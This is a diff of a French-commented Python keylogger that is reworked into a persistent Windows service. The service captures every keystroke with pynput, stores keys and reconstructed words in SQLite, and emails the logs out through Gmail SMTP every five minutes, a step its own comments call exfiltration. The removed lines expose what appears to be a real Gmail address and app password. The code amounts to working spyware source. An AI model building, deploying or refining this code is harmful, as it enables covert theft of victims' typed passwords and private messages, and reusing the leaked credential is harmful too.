@@ -1,52 +1,69 @@
 #!/usr/bin/env python3
 """
-Unified Keylogger with Periodic Email Reporting.
-
-- Captures keystrokes using pynput.
-- Stores data in SQLite (keylog.db).
-- Sends a full diagnostic report via Gmail SMTP every INTERVAL seconds.
-- Stops when Esc is pressed, sending a final report before exiting.
+Keylogger Windows Service
+- Capture clavier global (pynput)
+- Exfiltration SMTP périodique
+- Logging fichier absolu
+- Gestion robuste des erreurs
 """
 
 import os
+import sys
+import time
 import sqlite3
 import smtplib
-import sys
+import logging
 import threading
-import time
+import traceback
 from datetime import datetime
 from email.message import EmailMessage
+
+# --- Imports Service Windows ---
+import win32serviceutil
+import win32service
+import win32event
+import servicemanager
 
 try:
     from pynput import keyboard
 except ImportError:
-    sys.exit("Error: 'pynput' is required. Install it with: pip install pynput")
+    # En cas de test hors service, on peut simuler l'erreur
+    print("Erreur: pynput non installé. Installez-le avec: pip install pynput")
+    sys.exit(1)
 
 # ============================================================
 # 1. CONFIGURATION
 # ============================================================
 
-# SMTP / Gmail Configuration
 SMTP_HOST = "smtp.gmail.com"
 SMTP_PORT = 587
-EMAIL = "patrickmisamu77@gmail.com"
-APP_PASSWORD = "szhwjbdzylyutxxa"
-DESTINATAIRE = "patrickmisamu77@gmail.com"
+EMAIL = "xxxxxxxxx@gmail.com"
+APP_PASSWORD = "xxxxxxxxxx"
+DESTINATAIRE = "xxxxxxxxxx@gmail.com"
 
-# Application Configuration
-DB_PATH = "keylog.db"
-INTERVALLE = 10  # Seconds between reports
-DEFAULT_DB = DB_PATH
+# Chemins Absolus (Critique pour un service)
+APP_DIR = r"C:\ProgramData\TestKeylogger"
+DB_PATH = os.path.join(APP_DIR, "keylog.db")
+LOG_FILE = os.path.join(APP_DIR, "keylogger.log")
 
-# Internal state for the exfiltration thread
-_exfil_state = {"stop": False}
+INTERVALLE = 300  # Secondes entre deux envois 
+
+# Configuration Logging
+logging.basicConfig(
+    filename=LOG_FILE,
+    level=logging.INFO,
+    format='%(asctime)s [%(levelname)s] %(message)s',
+    datefmt='%Y-%m-%d %H:%M:%S'
+)
+logger = logging.getLogger(__name__)
 
 # ============================================================
-# 2. DATABASE & KEY PROCESSING
+# 2. LOGIQUE MÉTIER (Keylogger + SMTP)
 # ============================================================
 
 def init_db(path):
-    """Initialize the SQLite database with required tables."""
+    """Initialise la base SQLite."""
+    os.makedirs(os.path.dirname(path), exist_ok=True)
     conn = sqlite3.connect(path, check_same_thread=False)
     conn.execute(
         "CREATE TABLE IF NOT EXISTS words ("
@@ -64,7 +81,7 @@ def init_db(path):
     return conn
 
 def serialize_key(key):
-    """Convert a pynput key to a storable string."""
+    """Convertit une touche pynput en string."""
     if key is None:
         return "unknown"
     if isinstance(key, keyboard.Key):
@@ -75,16 +92,17 @@ def serialize_key(key):
     return "unknown"
 
 class WordProcessor:
-    """Turns key presses into completed words."""
-
+    """Reconstruction des mots."""
     def __init__(self, on_word=None):
         self._current = []
         self._on_word = on_word
 
     def press(self, key):
-        """Handle one key press. Returns False to stop listener."""
         if key == keyboard.Key.esc:
-            return False
+            # Dans un service, ESC ne doit pas arrêter le service, 
+            # mais on peut le logger comme touche spéciale.
+            # On retourne True pour continuer l'écoute.
+            pass 
         if key == keyboard.Key.backspace:
             if self._current:
                 self._current.pop()
@@ -106,21 +124,15 @@ class WordProcessor:
             self._on_word(word)
         self._current = []
 
-# ============================================================
-# 3. EMAIL REPORTING LOGIC
-# ============================================================
-
 def generer_rapport():
-    """Generates the text content for the email report."""
+    """Génère le contenu du rapport email."""
     try:
         with sqlite3.connect(DB_PATH) as conn:
             cursor = conn.cursor()
             rapport = []
-
-            # Words table details
             cursor.execute("SELECT word, timestamp FROM words ORDER BY id ASC")
             rows_words = cursor.fetchall()
-
+            
             if rows_words:
                 mots_formates = "\n".join(
                     f"  - {word} (timestamp : {ts})" for word, ts in rows_words
@@ -133,22 +145,19 @@ def generer_rapport():
             else:
                 rapport.append("Table : words\nAucun mot enregistré.\n")
 
-            # Keys table stats
             cursor.execute("SELECT COUNT(*), MAX(timestamp) FROM keys")
             total_keys, derniere_activite_keys = cursor.fetchone()
-
             rapport.append(
                 f"Table : keys\n"
                 f"Nombre d'enregistrements : {total_keys}\n"
                 f"Derniere activite : {derniere_activite_keys}\n"
             )
-
             return "\n".join(rapport)
     except sqlite3.Error as e:
         return f"Database Error: {e}"
 
 def envoyer_mail(numero):
-    """Builds and sends the email report."""
+    """Envoie le rapport par email avec retry logic."""
     msg = EmailMessage()
     msg["Subject"] = f"Rapport keylog.db #{numero}"
     msg["From"] = EMAIL
@@ -162,113 +171,164 @@ def envoyer_mail(numero):
     )
     msg.set_content(contenu)
 
-    with smtplib.SMTP(SMTP_HOST, SMTP_PORT, timeout=30) as server:
-        server.ehlo()
-        server.starttls()
-        server.ehlo()
-        server.login(EMAIL, APP_PASSWORD)
-        server.send_message(msg)
-
-def exfil_loop():
-    """Background thread: sends report every INTERVALLE seconds."""
-    compteur = 0
-    while not _exfil_state["stop"]:
-        time.sleep(INTERVALLE)
-        if _exfil_state["stop"]:
-            break
-        
-        compteur += 1
+    for attempt in range(3):
         try:
-            envoyer_mail(compteur)
-            print(f"[{time.strftime('%H:%M:%S')}] [INFO] Rapport #{compteur} envoyé.")
+            with smtplib.SMTP(SMTP_HOST, SMTP_PORT, timeout=30) as server:
+                server.ehlo()
+                server.starttls()
+                server.ehlo()
+                server.login(EMAIL, APP_PASSWORD)
+                server.send_message(msg)
+            logger.info(f"Email #{numero} envoyé avec succès.")
+            return True
         except smtplib.SMTPAuthenticationError:
-            print("[ERREUR] Authentification Gmail refusée. Vérifiez le mot de passe d'application.")
-            break
+            logger.critical("Erreur d'authentification SMTP. Vérifiez APP_PASSWORD.")
+            return False
         except Exception as e:
-            print(f"[ERREUR ENVOI] {e}")
+            logger.warning(f"Échec tentative {attempt+1}/3 pour l'email: {e}")
+            time.sleep(5)
+    return False
 
-# ============================================================
-# 4. CAPTURE LOGIC
-# ============================================================
-
-def capture(db_path):
-    """Listens for keystrokes and stores them in the database."""
-    conn = init_db(db_path)
+def capture_loop(is_running_check):
+    """
+    Boucle de capture clavier.
+    is_running_check: fonction qui retourne False si le service doit s'arrêter.
+    """
+    conn = init_db(DB_PATH)
     cur = conn.cursor()
 
     def record_key(key):
-        cur.execute(
-            "INSERT INTO keys (key, timestamp) VALUES (?, ?)",
-            (serialize_key(key), time.time()),
-        )
-        conn.commit()
+        try:
+            cur.execute(
+                "INSERT INTO keys (key, timestamp) VALUES (?, ?)",
+                (serialize_key(key), time.time()),
+            )
+            conn.commit()
+        except sqlite3.Error as e:
+            logger.error(f"Erreur DB insert key: {e}")
 
     def on_word(word):
-        cur.execute(
-            "INSERT INTO words (word, timestamp) VALUES (?, ?)",
-            (word, time.time()),
-        )
-        conn.commit()
+        try:
+            cur.execute(
+                "INSERT INTO words (word, timestamp) VALUES (?, ?)",
+                (word, time.time()),
+            )
+            conn.commit()
+        except sqlite3.Error as e:
+            logger.error(f"Erreur DB insert word: {e}")
 
     proc = WordProcessor(on_word=on_word)
 
     def on_press(key):
         record_key(key)
-        return proc.press(key)
+        # proc.press retourne False seulement si on veut stopper le listener
+        # Ici, on ignore le retour False de proc pour rester actif tant que le service tourne
+        proc.press(key)
+        return True
 
+    logger.info("Démarrage du listener clavier...")
     with keyboard.Listener(on_press=on_press) as listener:
-        listener.join()
-    
+        # Attend que le service soit stoppé
+        while is_running_check():
+            listener.join(timeout=1)
+            if not is_running_check():
+                break
+        
+    logger.info("Arrêt du listener clavier.")
     conn.close()
 
+def exfil_loop(is_running_check):
+    """Boucle d'exfiltration email."""
+    compteur = 0
+    logger.info("Démarrage de la boucle d'exfiltration.")
+    while is_running_check():
+        # Sleep découpage pour réactivité au stop
+        for _ in range(INTERVALLE * 10):
+            if not is_running_check():
+                break
+            time.sleep(0.1)
+            
+        if not is_running_check():
+            break
+        
+        compteur += 1
+        try:
+            envoyer_mail(compteur)
+        except Exception as e:
+            logger.error(f"Erreur inattendue dans exfil_loop: {e}")
+            logger.debug(traceback.format_exc())
+
 # ============================================================
-# 5. MAIN EXECUTION
+# 3. CLASSE SERVICE WINDOWS
 # ============================================================
 
-def main():
-    print("\n" + "=" * 50)
-    print("       KEYLOGGER UNIFIED (CAPTURE + EMAIL)")
-    print("=" * 50)
-    print(f"Base de données : {DB_PATH}")
-    print(f"Expéditeur      : {EMAIL}")
-    print(f"Destinataire    : {DESTINATAIRE}")
-    print(f"Intervalle      : {INTERVALLE} secondes")
-    print("=" * 50)
-    print("[INFO] Capture active. Appuyez sur ESC pour arrêter.")
-    print("=" * 50 + "\n")
+class KeyloggerService(win32serviceutil.ServiceFramework):
+    _svc_name_ = "keylogger"
+    _svc_display_name_ = "TestKeylogger"
+    _svc_description_ = "Service de capture clavier et exfiltration SMTP."
 
-    # Initialize DB before starting threads
-    init_db(DB_PATH).close()
+    def __init__(self, args):
+        win32serviceutil.ServiceFramework.__init__(self, args)
+        self.hWaitStop = win32event.CreateEvent(None, 0, 0, None)
+        self.is_running = True
+        self._threads = []
 
-    # Start background email thread
-    email_thread = threading.Thread(target=exfil_loop, daemon=True)
-    email_thread.start()
+    def SvcStop(self):
+        """Appelé quand Windows demande l'arrêt du service."""
+        self.ReportServiceStatus(win32service.SERVICE_STOP_PENDING)
+        logger.info("Arrêt du service demandé...")
+        
+        self.is_running = False
+        win32event.SetEvent(self.hWaitStop)
+        
+        # Attendre la fin des threads
+        for t in self._threads:
+            if t.is_alive():
+                t.join(timeout=5)
+                
+        logger.info("Service arrêté proprement.")
 
-    # Start keyboard capture (blocks until Esc is pressed)
-    capture(DB_PATH)
+    def SvcDoRun(self):
+        """Appelé quand Windows démarre le service."""
+        # 1. Déclarer le service comme "RUNNING" immédiatement
+        # Sinon, erreur 1053 si la logique prend trop de temps
+        self.ReportServiceStatus(win32service.SERVICE_RUNNING)
+        servicemanager.LogMsg(servicemanager.EVENTLOG_INFORMATION_TYPE,
+                              servicemanager.PYS_SERVICE_STARTED,
+                              f"{self._svc_name_} démarré.")
+        
+        logger.info(f"Service démarré avec le PID {os.getpid()}.")
+        
+        # 2. Lancer les threads métier
+        # On passe une lambda qui vérifie self.is_running
+        # pour que les boucles s'arrêtent proprement
+        
+        thread_capture = threading.Thread(
+            target=capture_loop, 
+            args=(lambda: self.is_running,),
+            daemon=True
+        )
+        thread_exfil = threading.Thread(
+            target=exfil_loop, 
+            args=(lambda: self.is_running,),
+            daemon=True
+        )
+        
+        self._threads = [thread_capture, thread_exfil]
+        
+        for t in self._threads:
+            t.start()
 
-    # Stop background thread
-    _exfil_state["stop"] = True
-    email_thread.join(timeout=2)
+        # 3. Attendre le signal d'arrêt (hWaitStop)
+        # C'est le thread principal du service qui bloque ici.
+        # Quand SvcStop est appelé, l'événement est set et WaitForSingleObject retourne.
+        win32event.WaitForSingleObject(self.hWaitStop, win32event.INFINITE)
 
-    # Final flush: send one last report with all data
-    print("\n[INFO] Arrêt demandé. Envoi du rapport final...")
-    try:
-        envoyer_mail(9999) # Use a distinct ID for the final manual flush
-        print("[INFO] Rapport final envoyé.")
-    except Exception as e:
-        print(f"[ERREUR] Échec de l'envoi final: {e}")
+# ============================================================
+# 4. POINT D'ENTRÉE
+# ============================================================
 
-    # Display summary in console
-    try:
-        conn = sqlite3.connect(DB_PATH)
-        cur = conn.execute("SELECT word FROM words ORDER BY id")
-        words = [row[0] for row in cur.fetchall()]
-        conn.close()
-        print("\n--- Résumé des mots capturés ---")
-        print(" ".join(words) if words else "(Aucun mot capturé)")
-    except Exception:
-        pass
-
-if __name__ == "__main__":
-    main()
+if __name__ == '__main__':
+    # Gère les commandes install, remove, start, stop, debug
+    # 'debug' lance le service en console pour le débogage
+    win32serviceutil.HandleCommandLine(KeyloggerService)
